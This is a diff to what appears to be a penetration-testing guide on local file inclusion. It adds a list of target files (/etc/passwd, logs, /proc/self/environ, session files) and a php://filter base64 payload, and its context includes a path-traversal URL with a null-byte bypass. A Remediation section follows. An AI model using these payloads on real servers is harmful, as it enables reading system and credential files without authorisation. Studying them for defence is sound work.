@@ -47,6 +47,20 @@ or
 www.test.com/index.php?file=../../../../../../etc/passwd%00jpg
 ```
 
+# Common Files
+
+* /etc/passwd
+* /var/log/mail/USER
+* /var/log/apache2/access.log
+* /proc/self/environ
+* /tmp/sess_ID and /var/lib/php5/sess_ID
+* /var/log/auth.log
+ 
+If trying all above you still cannot access the server, you can try the following:
+
+```
+php://filter/read=convert.base64-encode/resource=FILETOREAD” 
+```
 
 # Remediation
 
